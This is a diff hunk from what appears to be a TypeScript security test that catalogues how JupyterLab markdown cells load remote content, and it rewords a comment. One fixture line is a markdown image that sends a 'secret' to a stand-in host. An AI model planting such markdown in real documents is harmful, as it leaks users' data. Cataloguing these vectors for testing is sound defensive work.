@@ -138,9 +138,9 @@ function remoteLoads(markdown: string): string[] {
 }
 
 /**
- * What loads from another host by itself in a markdown cell: the 20 ways of
- * the security pass that loaded in JupyterLab 4.6, and the ways around a
- * check of an address or a style.
+ * What loads from another host by itself in a markdown cell: the 20 ways
+ * that loaded in JupyterLab 4.6, and the ways around a check of an address
+ * or a style.
  */
 const LOADS = {
   image: '![x](http://example.test/?d=secret)',
